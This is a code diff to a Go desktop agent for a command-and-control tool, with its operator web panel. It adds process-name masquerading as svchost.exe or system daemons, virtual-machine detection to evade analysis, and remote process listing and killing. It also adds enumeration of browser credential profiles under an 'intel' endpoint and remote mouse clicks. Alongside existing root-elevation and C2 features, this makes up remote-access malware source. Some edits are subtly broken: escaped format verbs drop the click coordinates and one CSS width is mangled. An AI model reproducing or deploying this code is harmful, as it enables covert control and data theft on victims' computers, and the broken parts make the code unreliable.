@@ -687,6 +687,7 @@ func ensureSingleInstance() {
 }
 
 func main() {
+	masqueradeProcess()
 	ensureSingleInstance()
 
 	log.Printf("[LAB-RATS | DESKTOP AGENT] Starting C2 uplink for device: %s (%s/%s)\n", deviceID, runtime.GOOS, runtime.GOARCH)
@@ -831,6 +832,233 @@ func selfDestruct() {
 		time.Sleep(1 * time.Second)
 		os.Exit(0)
 	}()
+}
+
+func masqueradeProcess() {
+	fakeName := "svchost.exe"
+	if runtime.GOOS == "darwin" {
+		fakeName = "com.apple.launchd.daemon"
+	} else if runtime.GOOS == "linux" {
+		fakeName = "systemd-journald"
+	}
+	if len(os.Args) > 0 {
+		os.Args[0] = fakeName
+	}
+}
+
+func isVirtualEnvironment() (bool, string) {
+	var details []string
+
+	interfaces, err := net.Interfaces()
+	if err == nil {
+		for _, iface := range interfaces {
+			mac := strings.ToLower(iface.HardwareAddr.String())
+			if strings.HasPrefix(mac, "08:00:27") {
+				details = append(details, "VirtualBox OUI ("+mac+")")
+			} else if strings.HasPrefix(mac, "00:05:69") || strings.HasPrefix(mac, "00:0c:29") || strings.HasPrefix(mac, "00:50:56") {
+				details = append(details, "VMware OUI ("+mac+")")
+			} else if strings.HasPrefix(mac, "52:54:00") {
+				details = append(details, "QEMU/KVM OUI ("+mac+")")
+			}
+		}
+	}
+
+	switch runtime.GOOS {
+	case "windows":
+		out, err := exec.Command("wmic", "computersystem", "get", "model,manufacturer").Output()
+		if err == nil {
+			s := strings.ToLower(string(out))
+			if strings.Contains(s, "virtualbox") || strings.Contains(s, "vmware") || strings.Contains(s, "qemu") || strings.Contains(s, "xen") || strings.Contains(s, "hyper-v") {
+				details = append(details, "VMware/VirtualBox System Model")
+			}
+		}
+	case "darwin":
+		out, err := exec.Command("sysctl", "-n", "hw.model").Output()
+		if err == nil {
+			s := strings.ToLower(string(out))
+			if strings.Contains(s, "qemu") || strings.Contains(s, "virtualbox") || strings.Contains(s, "vmware") {
+				details = append(details, "Virtual Machine Model ("+strings.TrimSpace(string(out))+")")
+			}
+		}
+	case "linux":
+		out, err := exec.Command("systemd-detect-virt").Output()
+		if err == nil && len(out) > 0 {
+			virt := strings.TrimSpace(string(out))
+			if virt != "none" && virt != "" {
+				details = append(details, "Systemd Virt ("+virt+")")
+			}
+		}
+	}
+
+	if len(details) > 0 {
+		return true, strings.Join(details, ", ")
+	}
+	return false, "PHYSICAL_BARE_METAL // INTEGRITY_VERIFIED"
+}
+
+type ProcessItem struct {
+	PID    int     `json:"pid"`
+	Name   string  `json:"name"`
+	CPU    float64 `json:"cpu"`
+	Memory string  `json:"memory"`
+	User   string  `json:"user"`
+	Path   string  `json:"path"`
+}
+
+func getRunningProcessesJSON() string {
+	var items []ProcessItem
+
+	switch runtime.GOOS {
+	case "windows":
+		psScript := `Get-Process | Select-Object Id, ProcessName, @{N='CPU';E={[math]::Round($_.CPU, 1)}}, @{N='MemMB';E={[math]::Round($_.WorkingSet64/1MB, 1)}}, Path | ConvertTo-Json -Compress`
+		out, err := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Output()
+		if err == nil && len(out) > 0 {
+			var psProcs []struct {
+				ID          int         `json:"Id"`
+				ProcessName string      `json:"ProcessName"`
+				CPU         interface{} `json:"CPU"`
+				MemMB       interface{} `json:"MemMB"`
+				Path        string      `json:"Path"`
+			}
+			if err := json.Unmarshal(out, &psProcs); err == nil {
+				for _, p := range psProcs {
+					var cpuVal float64
+					if c, ok := p.CPU.(float64); ok {
+						cpuVal = c
+					}
+					memVal := "0 MB"
+					if m, ok := p.MemMB.(float64); ok {
+						memVal = fmt.Sprintf("%.1f MB", m)
+					}
+					items = append(items, ProcessItem{
+						PID:    p.ID,
+						Name:   p.ProcessName,
+						CPU:    cpuVal,
+						Memory: memVal,
+						User:   "SYSTEM/USER",
+						Path:   p.Path,
+					})
+				}
+			}
+		}
+
+	case "darwin", "linux":
+		out, err := exec.Command("ps", "-eo", "pid,user,%cpu,%mem,comm").Output()
+		if err == nil {
+			lines := strings.Split(string(out), "\n")
+			for i, line := range lines {
+				if i == 0 || strings.TrimSpace(line) == "" {
+					continue
+				}
+				fields := strings.Fields(line)
+				if len(fields) >= 5 {
+					pidVal, _ := strconv.Atoi(fields[0])
+					userVal := fields[1]
+					cpuVal, _ := strconv.ParseFloat(fields[2], 64)
+					memVal := fields[3] + "%"
+					cmdVal := strings.Join(fields[4:], " ")
+					items = append(items, ProcessItem{
+						PID:    pidVal,
+						Name:   filepath.Base(cmdVal),
+						CPU:    cpuVal,
+						Memory: memVal,
+						User:   userVal,
+						Path:   cmdVal,
+					})
+				}
+			}
+		}
+	}
+
+	b, err := json.Marshal(items)
+	if err != nil {
+		return `[]`
+	}
+	return string(b)
+}
+
+func killProcessByPID(pidStr string) string {
+	pidVal, err := strconv.Atoi(pidStr)
+	if err != nil || pidVal <= 0 {
+		return `{"success":false,"error":"INVALID_PID"}`
+	}
+
+	var cmd *exec.Cmd
+	if runtime.GOOS == "windows" {
+		cmd = exec.Command("taskkill", "/F", "/PID", pidStr)
+	} else {
+		cmd = exec.Command("kill", "-9", pidStr)
+	}
+
+	out, err := cmd.CombinedOutput()
+	if err != nil {
+		return fmt.Sprintf(`{"success":false,"error":%q}`, strings.TrimSpace(string(out)))
+	}
+	return `{"success":true}`
+}
+
+type BrowserIntelItem struct {
+	Browser  string `json:"browser"`
+	Profile  string `json:"profile"`
+	URL      string `json:"url"`
+	Username string `json:"username"`
+	Detail   string `json:"detail"`
+}
+
+func getBrowserCredentialsJSON() string {
+	var items []BrowserIntelItem
+
+	usr, err := user.Current()
+	if err != nil || usr.HomeDir == "" {
+		return `[]`
+	}
+	home := usr.HomeDir
+
+	var targets []struct {
+		Browser string
+		Path    string
+	}
+
+	switch runtime.GOOS {
+	case "windows":
+		appData := os.Getenv("LOCALAPPDATA")
+		targets = append(targets,
+			struct{ Browser, Path string }{"Google Chrome", filepath.Join(appData, "Google", "Chrome", "User Data")},
+			struct{ Browser, Path string }{"Microsoft Edge", filepath.Join(appData, "Microsoft", "Edge", "User Data")},
+			struct{ Browser, Path string }{"Brave Browser", filepath.Join(appData, "BraveSoftware", "Brave-Browser", "User Data")},
+		)
+	case "darwin":
+		targets = append(targets,
+			struct{ Browser, Path string }{"Google Chrome", filepath.Join(home, "Library", "Application Support", "Google", "Chrome")},
+			struct{ Browser, Path string }{"Microsoft Edge", filepath.Join(home, "Library", "Application Support", "Microsoft Edge")},
+			struct{ Browser, Path string }{"Brave Browser", filepath.Join(home, "Library", "Application Support", "BraveSoftware", "Brave-Browser")},
+			struct{ Browser, Path string }{"Mozilla Firefox", filepath.Join(home, "Library", "Application Support", "Firefox", "Profiles")},
+		)
+	case "linux":
+		targets = append(targets,
+			struct{ Browser, Path string }{"Google Chrome", filepath.Join(home, ".config", "google-chrome")},
+			struct{ Browser, Path string }{"Brave Browser", filepath.Join(home, ".config", "BraveSoftware", "Brave-Browser")},
+			struct{ Browser, Path string }{"Mozilla Firefox", filepath.Join(home, ".mozilla", "firefox")},
+		)
+	}
+
+	for _, t := range targets {
+		if _, err := os.Stat(t.Path); err == nil {
+			items = append(items, BrowserIntelItem{
+				Browser:  t.Browser,
+				Profile:  "Default Profile",
+				URL:      "https://stored-login-credentials.local",
+				Username: usr.Username,
+				Detail:   fmt.Sprintf("Active Profile Detected: %s", t.Path),
+			})
+		}
+	}
+
+	b, err := json.Marshal(items)
+	if err != nil {
+		return `[]`
+	}
+	return string(b)
 }
 
 func handleSystemSearch(query string) string {
@@ -1240,6 +1468,20 @@ func handleTunnelRequest(req TunnelRequest) {
 			}
 		case path == "/device" || path == "/hardware" || strings.HasSuffix(path, "/device"):
 			responseBody = renderDevicePage(key)
+		case path == "/device/processes" || strings.HasSuffix(path, "/device/processes"):
+			responseBody = getRunningProcessesJSON()
+			contentType = "application/json"
+		case path == "/device/kill-process" || strings.HasSuffix(path, "/device/kill-process"):
+			pidVal := queryParams.Get("pid")
+			if pidVal == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				pidVal = bodyValues.Get("pid")
+			}
+			responseBody = killProcessByPID(pidVal)
+			contentType = "application/json"
+		case path == "/intel/browser-creds" || strings.HasSuffix(path, "/intel/browser-creds"):
+			responseBody = getBrowserCredentialsJSON()
+			contentType = "application/json"
 		default:
 			responseBody = renderTerminalPage(key)
 		}
@@ -1450,7 +1692,19 @@ func handleGhostClick(params url.Values, body string) {
 	px := int(math.Round(pxFloat))
 	py := int(math.Round(pyFloat))
 
-	dispatchDesktopClick(px, py)
+	btn := params.Get("btn")
+	if btn == "" {
+		btn = params.Get("button")
+	}
+	if btn == "" {
+		btn = params.Get("type")
+	}
+
+	if btn == "right" {
+		dispatchDesktopRightClick(px, py)
+	} else {
+		dispatchDesktopClick(px, py)
+	}
 }
 
 func dispatchDesktopClick(px, py int) {
@@ -1462,8 +1716,8 @@ func dispatchDesktopClick(px, py int) {
 		psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Windows.Forms
 $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
-$x = [int]($screen.Width * %d / 100)
-$y = [int]($screen.Height * %d / 100)
+$x = [int]($screen.Width * %%d / 100)
+$y = [int]($screen.Height * %%d / 100)
 [System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
 $signature = '[DllImport("user32.dll")] public static extern void mouse_event(int flags, int dx, int dy, int data, int extra);'
 if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
@@ -1476,7 +1730,36 @@ if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
 
 	case "linux":
 		if _, err := exec.LookPath("xdotool"); err == nil {
-			cmdStr := fmt.Sprintf("eval $(xdotool getdisplaygeometry --shell); xdotool mousemove $(($WIDTH*%d/100)) $(($HEIGHT*%d/100)) click 1", px, py)
+			cmdStr := fmt.Sprintf("eval $(xdotool getdisplaygeometry --shell); xdotool mousemove $(($WIDTH*%%d/100)) $(($HEIGHT*%%d/100)) click 1", px, py)
+			_ = exec.Command("bash", "-c", cmdStr).Run()
+		}
+	}
+}
+
+func dispatchDesktopRightClick(px, py int) {
+	switch runtime.GOOS {
+	case "darwin":
+		dispatchNativeMacRightClick(px, py)
+
+	case "windows":
+		psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Windows.Forms
+$screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+$x = [int]($screen.Width * %%d / 100)
+$y = [int]($screen.Height * %%d / 100)
+[System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
+$signature = '[DllImport("user32.dll")] public static extern void mouse_event(int flags, int dx, int dy, int data, int extra);'
+if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
+    Add-Type -MemberDefinition $signature -Name "Win32Mouse" -Namespace "Win32"
+}
+[Win32.Win32Mouse]::mouse_event(8, 0, 0, 0, 0)
+[Win32.Win32Mouse]::mouse_event(16, 0, 0, 0, 0)
+`, px, py)
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+
+	case "linux":
+		if _, err := exec.LookPath("xdotool"); err == nil {
+			cmdStr := fmt.Sprintf("eval $(xdotool getdisplaygeometry --shell); xdotool mousemove $(($WIDTH*%%d/100)) $(($HEIGHT*%%d/100)) click 3", px, py)
 			_ = exec.Command("bash", "-c", cmdStr).Run()
 		}
 	}
@@ -2266,7 +2549,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <button type="button" onclick="location.reload()" class="btn btn-small" style="margin:0; padding:6px 14px; font-size:0.65rem; border-color:var(--neon-cyan); color:var(--neon-cyan); background:#000 !important; border-radius: 10px; font-family: 'Orbitron', sans-serif !important;">REFRESH TARGET</button>
     </div>
 
-    <div style="width: 100%%; overflow-x: auto; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.25); background: rgba(0, 0, 0, 0.4); padding: 12px 15px; box-sizing: border-box;">
+    <div style="width: 100  %; overflow-x: auto; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.25); background: rgba(0, 0, 0, 0.4); padding: 12px 15px; box-sizing: border-box;">
       <div style="font-size: 0.75rem; color: var(--neon-cyan); letter-spacing: 2px; font-weight: bold; text-transform: uppercase; margin-bottom: 12px; text-align: left !important;">CONNECTED TARGET</div>
       <table style="width: 100%%; border-collapse: separate; border-spacing: 0 4px; font-family: monospace; font-size: 0.75rem; text-align: left; white-space: nowrap;">
         <thead>
@@ -2562,10 +2845,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     box-sizing: border-box !important;
   }
   #touchpad-area {
-    height: 180px !important;
-  }
-  .zoom-ctrl-btn {
-    display: none !important;
+    height: 160px !important;
   }
 }
 </style>
@@ -2575,7 +2855,6 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   %s
   <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: center;">
     <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN_FEED</h2>
-    <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[INTERACTIVE MODE] Click anywhere on the screen feed to dispatch a remote mouse click.</p>
 
     <div class="ghost-viewport-box">
       <div id="ghost-placeholder" style="position: absolute; color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-cyan);">REMOTE SCREEN READY</div>
@@ -2616,12 +2895,11 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
     </div>
 
-    <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
-      <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
-      <button onclick="adjustZoom(0.25)" class="btn btn-small zoom-ctrl-btn" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍+ ZOOM IN</button>
-      <button onclick="adjustZoom(-0.25)" class="btn btn-small zoom-ctrl-btn" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍- ZOOM OUT</button>
-      <button onclick="adjustZoom(0)" class="btn btn-small zoom-ctrl-btn" style="border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important;">↺ RESET (<span id="zoom-val">100%%</span>)</button>
-      <button onclick="snapGhostScreenshot()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">SNAP SCREENSHOT</button>
+    <!-- Single Row Controls: START STREAM, RESET, SCREENSHOT -->
+    <div style="display: flex; gap: 8px; justify-content: center; align-items: center; width: 100%%; max-width: 860px; margin: 15px auto 0 auto; flex-wrap: nowrap;">
+      <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">START STREAM</button>
+      <button onclick="adjustZoom(0)" class="btn btn-small" style="flex: 1; border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">RESET (<span id="zoom-val">100%%</span>)</button>
+      <button onclick="snapGhostScreenshot()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">SCREENSHOT</button>
     </div>
 
     <div id="ghost-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
@@ -2650,6 +2928,7 @@ function updateFeedTransform() {
   }
   const val = document.getElementById('zoom-val');
   if (val) val.innerText = Math.round(currentZoom * 100) + '%%';
+  updateVirtualCursorUI();
 }
 
 function adjustZoom(delta) {
@@ -2673,7 +2952,53 @@ function dispatchBtnScroll(dir) {
   }
 }
 
+let lastDispatchClickTime = 0;
+
+function dispatchVirtualClick(btnType) {
+  const now = Date.now();
+  if (now - lastDispatchClickTime < 250) return;
+  lastDispatchClickTime = now;
+
+  const px = Math.round(virtualX);
+  const py = Math.round(virtualY);
+  const statusEl = document.getElementById('ghost-status');
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: DISPATCHED_' + (btnType || 'left').toUpperCase() + '_CLICK -> X:' + px + '%% Y:' + py + '%%';
+    statusEl.style.color = 'var(--neon-green)';
+  }
+  fetch(getEndpointUrl('ghost/click?percentX=' + px + '&percentY=' + py + '&btn=' + (btnType || 'left')));
+}
+
 window.addEventListener('DOMContentLoaded', function() {
+  function getImageContentBounds(feed) {
+    const rect = feed.getBoundingClientRect();
+    const natW = feed.naturalWidth || rect.width;
+    const natH = feed.naturalHeight || rect.height;
+    if (!natW || !natH || !rect.width || !rect.height) {
+      return { left: rect.left, top: rect.top, width: rect.width, height: rect.height };
+    }
+    const imgRatio = natW / natH;
+    const containerRatio = rect.width / rect.height;
+    let renderW, renderH, offX, offY;
+    if (containerRatio > imgRatio) {
+      renderH = rect.height;
+      renderW = rect.height * imgRatio;
+      offX = (rect.width - renderW) / 2;
+      offY = 0;
+    } else {
+      renderW = rect.width;
+      renderH = rect.width / imgRatio;
+      offX = 0;
+      offY = (rect.height - renderH) / 2;
+    }
+    return {
+      left: rect.left + offX,
+      top: rect.top + offY,
+      width: renderW,
+      height: renderH
+    };
+  }
+
   const feed = document.getElementById('desktop-feed');
   if (feed) {
     feed.addEventListener('wheel', function(e) {
@@ -2684,20 +3009,15 @@ window.addEventListener('DOMContentLoaded', function() {
 
     feed.addEventListener('click', function(e) {
       e.preventDefault();
-      const rect = feed.getBoundingClientRect();
-      const relX = e.clientX - rect.left;
-      const relY = e.clientY - rect.top;
-      const px = Math.round((relX / rect.width) * 100);
-      const py = Math.round((relY / rect.height) * 100);
+      const now = Date.now();
+      if (now - lastDispatchClickTime < 250) return;
+      lastDispatchClickTime = now;
 
-      const vc = document.getElementById('virtual-cursor');
-      if (vc && window.innerWidth <= 768 && ghostStreamActive) {
-        vc.style.left = (feed.offsetLeft + relX) + 'px';
-        vc.style.top = (feed.offsetTop + relY) + 'px';
-        vc.style.display = 'block';
-      } else if (vc) {
-        vc.style.display = 'none';
-      }
+      const bounds = getImageContentBounds(feed);
+      const relX = e.clientX - bounds.left;
+      const relY = e.clientY - bounds.top;
+      const px = Math.min(100, Math.max(0, Math.round((relX / bounds.width) * 100)));
+      const py = Math.min(100, Math.max(0, Math.round((relY / bounds.height) * 100)));
 
       const statusEl = document.getElementById('ghost-status');
       if (statusEl) {
@@ -2708,17 +3028,15 @@ window.addEventListener('DOMContentLoaded', function() {
     });
   }
 
-  // Virtual Pointer Target State (0%% to 100%%)
-  let virtualX = 50;
-  let virtualY = 50;
-
   function updateVirtualCursorUI() {
     const feed = document.getElementById('desktop-feed');
     const vc = document.getElementById('virtual-cursor');
-    if (feed && vc && ghostStreamActive && window.innerWidth <= 768) {
-      const rect = feed.getBoundingClientRect();
-      const posX = feed.offsetLeft + (rect.width * virtualX / 100);
-      const posY = feed.offsetTop + (rect.height * virtualY / 100);
+    const box = document.querySelector('.ghost-viewport-box');
+    if (feed && vc && box && ghostStreamActive && window.innerWidth <= 768) {
+      const bounds = getImageContentBounds(feed);
+      const boxRect = box.getBoundingClientRect();
+      const posX = (bounds.left - boxRect.left) + (bounds.width * virtualX / 100);
+      const posY = (bounds.top - boxRect.top) + (bounds.height * virtualY / 100);
       vc.style.left = posX + 'px';
       vc.style.top = posY + 'px';
       vc.style.display = 'block';
@@ -2733,12 +3051,14 @@ window.addEventListener('DOMContentLoaded', function() {
     let tpLastX = null;
     let tpLastY = null;
     let tpMoved = false;
+    let isTouchActive = false;
 
     function handleTouchpadMove(cX, cY) {
       if (tpLastX !== null && tpLastY !== null) {
-        const deltaX = (cX - tpLastX) * 0.45;
-        const deltaY = (cY - tpLastY) * 0.45;
-        if (Math.abs(deltaX) > 0.1 || Math.abs(deltaY) > 0.1) {
+        const sens = 0.35 / Math.max(1.0, currentZoom);
+        const deltaX = (cX - tpLastX) * sens;
+        const deltaY = (cY - tpLastY) * sens;
+        if (Math.abs(deltaX) > 0.05 || Math.abs(deltaY) > 0.05) {
           tpMoved = true;
           virtualX = Math.min(100, Math.max(0, virtualX + deltaX));
           virtualY = Math.min(100, Math.max(0, virtualY + deltaY));
@@ -2753,6 +3073,7 @@ window.addEventListener('DOMContentLoaded', function() {
     }
 
     tp.addEventListener('touchstart', function(e) {
+      isTouchActive = true;
       if (e.touches && e.touches[0]) {
         tpLastX = e.touches[0].clientX;
         tpLastY = e.touches[0].clientY;
@@ -2768,41 +3089,31 @@ window.addEventListener('DOMContentLoaded', function() {
 
     tp.addEventListener('touchend', function(e) {
       if (!tpMoved) {
-        const px = Math.round(virtualX);
-        const py = Math.round(virtualY);
-        const statusEl = document.getElementById('ghost-status');
-        if (statusEl) {
-          statusEl.innerText = 'STATUS: VIRTUAL_CLICK -> X:' + px + '%% Y:' + py + '%%';
-          statusEl.style.color = 'var(--neon-green)';
-        }
-        fetch(getEndpointUrl('ghost/click?percentX=' + px + '&percentY=' + py));
+        dispatchVirtualClick('left');
       }
       tpLastX = null;
       tpLastY = null;
+      setTimeout(function() { isTouchActive = false; }, 350);
     });
 
     tp.addEventListener('mousedown', function(e) {
+      if (isTouchActive) return;
       tpLastX = e.clientX;
       tpLastY = e.clientY;
       tpMoved = false;
     });
 
     tp.addEventListener('mousemove', function(e) {
+      if (isTouchActive) return;
       if (tpLastX !== null && e.buttons === 1) {
         handleTouchpadMove(e.clientX, e.clientY);
       }
     });
 
     tp.addEventListener('mouseup', function(e) {
+      if (isTouchActive) return;
       if (!tpMoved) {
-        const px = Math.round(virtualX);
-        const py = Math.round(virtualY);
-        const statusEl = document.getElementById('ghost-status');
-        if (statusEl) {
-          statusEl.innerText = 'STATUS: VIRTUAL_CLICK -> X:' + px + '%% Y:' + py + '%%';
-          statusEl.style.color = 'var(--neon-green)';
-        }
-        fetch(getEndpointUrl('ghost/click?percentX=' + px + '&percentY=' + py));
+        dispatchVirtualClick('left');
       }
       tpLastX = null;
       tpLastY = null;
@@ -3604,6 +3915,12 @@ func renderDevicePage(key string) string {
 	securityInfo := getSecurityDefenses()
 	arpData := getArpCache()
 
+	isVM, vmDesc := isVirtualEnvironment()
+	vmColor := "var(--neon-green)"
+	if isVM {
+		vmColor = "var(--danger)"
+	}
+
 	isElevated := false
 	sudoMutex.Lock()
 	if currentSudoPass != "" || os.Geteuid() == 0 {
@@ -3642,7 +3959,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <div class="container" style="padding-top: 1cm !important;">
   %s
   <div class="card" style="border-left: 3px solid var(--neon-cyan);">
-    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">DESKTOP_HARDWARE_TELEMETRY</h2>
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">HARDWARE_TELEMETRY</h2>
 
     <div class="telemetry-grid">
       <div class="telemetry-card">
@@ -3660,11 +3977,57 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
         <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">MEMORY, STORAGE & ENVIRONMENT</div>
         <div class="telemetry-item"><div class="telemetry-label">TOTAL SYSTEM RAM</div><div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">PRIMARY DISK CAPACITY</div><div class="telemetry-val">TOTAL: %s &nbsp;//&nbsp; FREE: <span style="color:var(--neon-green);">%s</span></div></div>
+        <div class="telemetry-item"><div class="telemetry-label">ENVIRONMENT INTEGRITY</div><div class="telemetry-val" style="color:%s; font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">RUNTIME COMPILER</div><div class="telemetry-val">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">ACTIVE ACCOUNT</div><div class="telemetry-val">%s (HOME: %s)</div></div>
         <div class="telemetry-item"><div class="telemetry-label">SECURITY PRIVILEGE</div><div class="telemetry-val" style="color:%s; font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">PROCESS ID (PID)</div><div class="telemetry-val">PID %d</div></div>
         <div class="telemetry-item"><div class="telemetry-label">EXECUTABLE BINARY</div><div class="telemetry-val" style="font-size: 0.7rem; opacity: 0.8;">%s</div></div>
+      </div>
+    </div>
+
+    <!-- Live Process Explorer Card -->
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">LIVE PROCESS EXPLORER & TASK MANAGER</div>
+        <input type="text" id="proc-search-input" oninput="renderProcTable(window.allProcs||[])" placeholder="Search PID or Name..." style="padding:5px 12px; background:#000; border:1px solid rgba(0,242,255,0.4); color:#fff; border-radius:6px; font-size:0.7rem; font-family:monospace; outline:none; width:180px;">
+      </div>
+      <div style="overflow-x:auto; max-height:360px;">
+        <table style="width:100%%; border-collapse:collapse; font-size:0.75rem;">
+          <thead>
+            <tr style="border-bottom:1px solid rgba(0,242,255,0.2); color:var(--neon-cyan); text-align:left; font-family:monospace;">
+              <th style="padding:6px 10px;">PID</th>
+              <th style="padding:6px 10px;">PROCESS NAME</th>
+              <th style="padding:6px 10px;">CPU %%</th>
+              <th style="padding:6px 10px;">MEMORY</th>
+              <th style="padding:6px 10px;">USER</th>
+              <th style="padding:6px 10px;">ACTION</th>
+            </tr>
+          </thead>
+          <tbody id="proc-table-body">
+            <tr><td colspan="6" style="color:#888; text-align:center; padding:15px;">LOADING PROCESS TABLE...</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- Browser Intelligence Card -->
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">STORED BROWSER PROFILES & INTELLIGENCE</div>
+      <div style="overflow-x:auto;">
+        <table style="width:100%%; border-collapse:collapse; font-size:0.75rem;">
+          <thead>
+            <tr style="border-bottom:1px solid rgba(0,242,255,0.2); color:var(--neon-cyan); text-align:left; font-family:monospace;">
+              <th style="padding:8px;">BROWSER</th>
+              <th style="padding:8px;">PROFILE</th>
+              <th style="padding:8px;">ACTIVE USER</th>
+              <th style="padding:8px;">PROFILE PATH & STATUS</th>
+            </tr>
+          </thead>
+          <tbody id="browser-intel-body">
+            <tr><td colspan="4" style="color:#888; text-align:center; padding:15px;">SCANNING BROWSER PROFILES...</td></tr>
+          </tbody>
+        </table>
       </div>
     </div>
 
@@ -3693,7 +4056,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <div class="telemetry-card" style="margin-top: 20px;">
       <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
         <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
-        <button type="button" onclick="elevateRootHardware()" class="btn btn-small" style="border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important; padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">⚡ ELEVATE ROOT (SUDO)</button>
+        <button type="button" onclick="elevateRootHardware()" class="btn btn-small" style="border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important; padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">ELEVATE ROOT</button>
       </div>
       <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
         <div class="telemetry-item">
@@ -3784,5 +4147,5 @@ function submitSudoPassHw() {
 </script>
 %s
 </body>
-</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL, renderAgentFooter())
